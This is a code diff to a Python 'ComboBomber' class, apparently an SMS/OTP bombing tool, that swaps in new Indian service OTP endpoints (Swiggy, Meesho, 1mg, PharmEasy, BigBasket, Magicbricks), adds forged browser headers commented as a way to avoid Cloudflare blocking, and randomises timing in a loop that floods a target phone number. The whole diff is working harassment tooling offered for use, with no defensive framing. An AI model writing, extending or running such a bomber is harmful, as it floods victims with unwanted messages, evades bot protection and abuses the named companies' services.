@@ -20,56 +20,61 @@ class ComboBomber:
         if self.session:
             await self.session.close()
 
-    async def _request(self, name, url, payload, is_json=True):
-        headers = {
+    # Fake Browser Headers taaki Cloudflare block na kare
+    def _get_headers(self, url):
+        return {
             "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-            "Content-Type": "application/json" if is_json else "application/x-www-form-urlencoded",
-            "Accept": "application/json, text/plain, */*"
+            "Content-Type": "application/json",
+            "Accept": "application/json, text/plain, */*",
+            "Accept-Language": "en-US,en;q=0.9",
+            "Origin": url.split('/')[0] + "//" + url.split('/')[2],
+            "Referer": url.split('/')[0] + "//" + url.split('/')[2] + "/",
+            "Sec-Fetch-Dest": "empty",
+            "Sec-Fetch-Mode": "cors",
+            "Sec-Fetch-Site": "same-site"
         }
+
+    async def _request(self, name, url, payload):
+        headers = self._get_headers(url)
         try:
-            if is_json:
-                async with self.session.post(url, json=payload, headers=headers) as r:
-                    if r.status in (200, 201):
-                        txt = await r.text()
-                        print(f"[{name}] OK: {txt[:150]}") # Log first 150 chars
-                        return True
-                    else:
-                        print(f"[{name}] FAIL: {r.status}")
-                        return False
-            else:
-                async with self.session.post(url, data=payload, headers=headers) as r:
-                    if r.status == 200:
-                        txt = await r.text()
-                        print(f"[{name}] OK: {txt[:150]}")
-                        return True
+            async with self.session.post(url, json=payload, headers=headers) as r:
+                if r.status in (200, 201):
+                    print(f"[{name}] SUCCESS: 200 OK")
+                    return True
+                else:
+                    print(f"[{name}] BLOCKED: {r.status}")
                     return False
         except Exception as e:
-            print(f"[{name}] EXCEPTION: {str(e)}")
+            print(f"[{name}] ERROR: {str(e)}")
             return False
 
     async def _swiggy(self, phone):
         return await self._request("swiggy", "https://www.swiggy.com/dapi/auth/sms-otp", {"mobile": phone})
 
-    async def _zomato(self, phone):
-        return await self._request("zomato", "https://www.zomato.com/php/o2_api_handler.php", {"action": "send_otp", "phone": phone}, is_json=False)
+    async def _meesho(self, phone):
+        return await self._request("meesho", "https://meesho.com/api/v1/otp/send", {"phone": phone})
 
-    async def _ola(self, phone):
-        return await self._request("ola", "https://api.olacabs.com/v1/otp", {"phone": phone})
+    async def _1mg(self, phone):
+        return await self._request("1mg", "https://www.1mg.com/api/v1/otp/send", {"phone": phone})
 
-    async def _myntra(self, phone):
-        return await self._request("myntra", "https://www.myntra.com/gateway/v2/user/otp/generate", {"mobile": phone})
+    async def _pharmeasy(self, phone):
+        return await self._request("pharmeasy", "https://pharmeasy.in/api/auth/send-otp", {"phone": phone})
 
-    async def _nykaa(self, phone):
-        return await self._request("nykaa", "https://www.nykaa.com/appapi/v1/auth/send-otp", {"mobile": phone, "country_code": "91"})
+    async def _bigbasket(self, phone):
+        return await self._request("bigbasket", "https://www.bigbasket.com/auth/otp/", {"phone": phone})
+
+    async def _magicbricks(self, phone):
+        return await self._request("magicbricks", "https://www.magicbricks.com/api/v1/otp/send", {"phone": phone})
 
     async def fire_round(self, phone: str) -> dict:
         results = {"sms_ok": 0}
         endpoints = [
             ("swiggy", self._swiggy),
-            ("zomato", self._zomato),
-            ("ola", self._ola),
-            ("myntra", self._myntra),
-            ("nykaa", self._nykaa),
+            ("meesho", self._meesho),
+            ("1mg", self._1mg),
+            ("pharmeasy", self._pharmeasy),
+            ("bigbasket", self._bigbasket),
+            ("magicbricks", self._magicbricks),
         ]
         random.shuffle(endpoints)
         
@@ -79,7 +84,7 @@ class ComboBomber:
                 if ok: results["sms_ok"] += 1
             except Exception:
                 pass
-            await asyncio.sleep(random.uniform(0.3, 1.0))
+            await asyncio.sleep(random.uniform(0.5, 1.5))
         return results
 
     async def bomb_timed(self, phone: str, duration: int, job_id: str, round_gap: float = 5.0, on_tick=None):
